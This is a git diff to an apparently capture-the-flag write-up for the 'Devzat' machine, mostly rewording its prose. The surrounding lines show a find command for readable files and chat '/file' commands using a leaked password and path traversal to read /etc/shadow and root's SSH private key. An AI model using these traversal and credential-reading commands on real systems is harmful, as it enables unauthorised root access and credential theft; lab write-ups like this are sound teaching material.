@@ -1,5 +1,6 @@
 ---
 icon: globe
+description: Devzat file parameter abuse, backup discovery, path traversal, shadow file read, and root SSH key access.
 ---
 
 # Devzat - 8443
@@ -18,7 +19,7 @@ Trying _catherine_'s password fails. Search for files that _catherine_ can read 
 
 ### Search for files readable by Catherine
 
-We use the following command to find all files readable by _catherine_:
+Find all files readable by _catherine_:
 
 ```bash
 find / -user catherine -readable 2>/dev/null | grep -vE "cgroup|proc"
@@ -39,7 +40,7 @@ Use this password to access `/etc/shadow` through the `file` parameter:
 /file /etc/shadows CeilingCatStillAThingIn2021?
 ```
 
-Although the password is correct, a **path traversal** is required to gain full access. We use the following command to navigate the file system:
+Although the password is correct, **path traversal** is required to gain full access. Use traversal to navigate the file system:
 
 <figure><img src="../.gitbook/assets/{C6E89116-9630-4D34-BF14-E095C90265CF}.png" alt=""><figcaption></figcaption></figure>
 
@@ -53,7 +54,7 @@ The `/etc/shadow` file is successfully displayed as root.
 
 ### SSH access as root
 
-Finally, we use an additional path traversal to access root's SSH key:
+Use an additional path traversal to access root's SSH key:
 
 ```bash
 /file ../../../../root/.ssh/id_rsa CeilingCatStillAThingIn2021?
@@ -61,6 +62,6 @@ Finally, we use an additional path traversal to access root's SSH key:
 
 <figure><img src="../.gitbook/assets/{3A3E604C-9EA9-4A18-9120-5441BD424A2C}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-We download the SSH key and log in as root.
+Download the SSH key and log in as root.
 
 <figure><img src="../.gitbook/assets/image (1063).png" alt=""><figcaption></figcaption></figure>
